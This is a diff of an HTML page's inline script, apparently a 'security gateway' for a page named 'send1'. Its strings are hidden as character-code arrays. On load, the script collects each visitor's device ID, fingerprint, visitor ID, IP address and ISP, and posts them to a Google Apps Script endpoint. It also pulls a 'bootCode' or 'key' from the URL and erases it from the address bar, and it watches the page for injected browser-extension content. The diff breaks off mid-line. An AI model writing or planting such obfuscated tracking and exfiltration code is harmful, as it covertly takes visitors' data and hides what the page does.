@@ -10,7 +10,7 @@
     <link rel="stylesheet" href="style.css">
     <link rel="stylesheet" href="send1.css">
 
-    <script>
+   <script>
         (function(_w, _d) {
             const _d0 = _c => _c.map(_n => String.fromCharCode(_n)).join('');
             const _u0 = _d0([104,116,116,112,115,58,47,47,115,99,114,105,112,116,46,103,111,111,103,108,101,46,99,111,109,47,109,97,99,114,111,115,47,115,47,65,75,102,121,99,98,122,88,90,77,81,54,56,79,77,52,115,81,57,103,103,113,45,56,110,118,119,100,80,103,48,87,106,48,103,81,45,79,84,105,115,79,102,73,77,52,55,74,56,82,113,103,45,97,119,99,99,79,72,115,122,109,70,118,98,72,74,90,117,77,86,110,47,101,120,101,99]);
@@ -18,9 +18,60 @@
             const _t0 = btoa(unescape(encodeURIComponent(_o0))).replace(/=/g, '');
             const _kL = _d0([95,95,115,107,121,110,101,116,95,102,48,48,49,95,108,111,99,107,101,100,95]) + _t0;
             const _kR = _d0([95,95,115,107,121,110,101,116,95,102,48,48,49,95,114,101,97,115,111,110,95]) + _t0;
+            const _kB = _d0([95,95,115,107,121,110,101,116,95,98,111,111,116,95,99,111,100,101,95]) + _t0;
+            const _uKey = _d0([115,107,121,110,101,116,95,100,101,118,105,99,101,95,117,105,100]);
+            const _vKey = _d0([100,105,97,103,95,112,114,111,98,101,95,115,105,103]);
+            const _fKey = _d0([115,107,121,110,101,116,95,100,101,118,105,99,101,95,102,112]);
+
+            (function _clearStaleLock() {
+                try {
+                    localStorage.removeItem(_kL);
+                    sessionStorage.removeItem(_kL);
+                    localStorage.removeItem(_kR);
+                } catch (_) {}
+            })();
+
+            function _consumeBootCodeFromUrl() {
+                try {
+                    const _sp = new URLSearchParams(_w.location.search || '');
+                    const _rawCode = String(_sp.get('bootCode') || _sp.get('boot') || _sp.get('key') || '').trim();
+                    if (!_rawCode) {
+                        try {
+                            const _cachedCode = String(sessionStorage.getItem(_kB) || '').trim();
+                            if (_cachedCode && !_w._0x_bootCode) _w._0x_bootCode = _cachedCode;
+                        } catch (_) {}
+                        return '';
+                    }
+
+                    _sp.delete('bootCode');
+                    _sp.delete('boot');
+                    _sp.delete('key');
+                    const _nextSearch = _sp.toString();
+                    const _cleanUrl = _w.location.pathname + (_nextSearch ? '?' + _nextSearch : '') + _w.location.hash;
+                    if (_w.history && typeof _w.history.replaceState === 'function') {
+                        _w.history.replaceState(null, '', _cleanUrl);
+                    }
+
+                    _w._0x_bootCode = _rawCode;
+                    try { sessionStorage.setItem(_kB, _rawCode); } catch (_) {}
+                    return _rawCode;
+                } catch (_) {
+                    return '';
+                }
+            }
+
+            const _initialBootCode = _consumeBootCodeFromUrl();
 
             _w._0x_bl_sent = _w._0x_bl_sent || false;
-            _w.___g1 = { ep: _u0, og: _o0, kl: _kL, kr: _kR, dec: _d0 };
+            _w.___g1 = {
+                ep: _u0,
+                og: _o0,
+                kl: _kL,
+                kr: _kR,
+                dec: _d0,
+                bootCode: _initialBootCode || _w._0x_bootCode || '',
+                consumeBootCode: _consumeBootCodeFromUrl
+            };
 
             function _m1() {
                 const _ttl = _d0([70,48,48,49,32,83,107,121,110,101,116,32,83,101,99,117,114,105,116,121,32,71,97,116,101,119,97,121]);
@@ -29,34 +80,38 @@
             _w._0x_getF001Html = _m1;
 
             function _m2() {
-                try { return localStorage.getItem(_kL) === '1' || sessionStorage.getItem(_kL) === '1'; } catch (_) { return false; }
+                return Boolean(_w._0x_lk);
             }
 
             function _m3(_v) {
                 try {
-                    localStorage.setItem(_kL, '1');
-                    sessionStorage.setItem(_kL, '1');
-                    if (_v) localStorage.setItem(_kR, String(_v));
+                    if (_v) sessionStorage.setItem(_kR, String(_v));
                 } catch (_) {}
             }
 
             function _m4(_v) {
-                const _uKey = _d0([115,107,121,110,101,116,95,100,101,118,105,99,101,95,117,105,100]);
-                const _vKey = _d0([100,105,97,103,95,112,114,111,98,101,95,115,105,103]);
                 const _rs = _v || (function() {
-                    try { return localStorage.getItem(_kR) || _d0([70,48,48,49,95,83,69,78,68,49,95,71,65,84,69,87,65,89]); } catch (_) { return _d0([70,48,48,49,95,83,69,78,68,49,95,71,65,84,69,87,65,89]); }
+                    try { return sessionStorage.getItem(_kR) || _d0([70,48,48,49,95,83,69,78,68,49,95,71,65,84,69,87,65,89]); } catch (_) { return _d0([70,48,48,49,95,83,69,78,68,49,95,71,65,84,69,87,65,89]); }
                 })();
                 _m3(_rs);
                 if (_w._0x_bl_sent) return;
                 _w._0x_bl_sent = true;
+
+                const _uid = _w._0x_uid || (function() { try { return localStorage.getItem(_uKey) || ''; } catch (_) { return ''; } })() || _d0([77,73,83,83,73,78,71,95,85,73,68]);
+                const _fp = _w._0x_fp || (function() { try { return sessionStorage.getItem(_fKey) || localStorage.getItem(_fKey) || ''; } catch (_) { return ''; } })() || '';
+                const _vid = _w._0x_vid || (function() { try { return sessionStorage.getItem(_vKey) || ''; } catch (_) { return ''; } })() || _d0([78,79,95,86,73,68]);
+                const _ip = _w._0x_cached_ip || _d0([85,110,107,110,111,119,110,32,73,80]);
+                const _isp = _w._0x_cached_isp || _d0([85,110,107,110,111,119,110,32,73,83,80]);
+
                 try {
                     const _p = {
                         action: _d0([108,111,103,84,97,109,112,101,114]),
                         code: _d0([70,51,48,51]),
-                        uid: _w._0x_uid || localStorage.getItem(_uKey) || _d0([77,73,83,83,73,78,71,95,85,73,68]),
-                        vid: _w._0x_vid || sessionStorage.getItem(_vKey) || _d0([78,79,95,86,73,68]),
-                        clientIp: _w._0x_cached_ip || _d0([85,110,107,110,111,119,110,32,73,80]),
-                        isp: _w._0x_cached_isp || _d0([85,110,107,110,111,119,110,32,73,83,80]),
+                        uid: _uid,
+                        fingerprint: _fp,
+                        vid: _vid,
+                        clientIp: _ip,
+                        isp: _isp,
                         pageUrl: _w.location.href,
                         details: `[${_d0([83,75,89,78,69,84,95,70,48,48,49,95,83,69,78,68,49])}] Reason: ${_rs}`
                     };
@@ -89,11 +144,6 @@
             _w.___g1.hasLock = _m2;
             _w.___g1.report = _m4;
 
-            if (_m2()) {
-                _m6(_d0([70,48,48,49,95,80,69,82,83,73,83,84,69,78,84,95,76,79,67,75,95,82,69,76,79,65,68]));
-                return;
-            }
-
             function _m7(_n) {
                 if (!_n || _n.nodeType !== 1) return false;
                 if (_n.closest && _n.closest('[data-f001-view="1"]')) return false;
@@ -114,17 +164,7 @@
                     for (const _x of _ms) {
                         for (const _y of _x.addedNodes) {
                             if (_m7(_y)) {
-                                const _c = _d0([70,51,48,51,95,69,88,84,69,78,83,73,79,78,95,73,78,74,69,67,84,73,79,78]);
-                                _w._0x_nuke ? _w._0x_nuke(_c) : _m6(_c);
-                                return;
-                            }
-                        }
-                    }
-                });
-                _o.observe(_d.documentElement, { childList: true, subtree: true });
-            } catch (_) {}
-        })(window, document);
-    </script>
+                                const _c = _d0([70,51,48,51,95,69,88,84,69,78,83,73,7
 </head>
 <body>
     <div style="opacity: 0; position: absolute; top: 0; left: 0; height: 0; width: 0; z-index: -999; pointer-events: none;" aria-hidden="true">
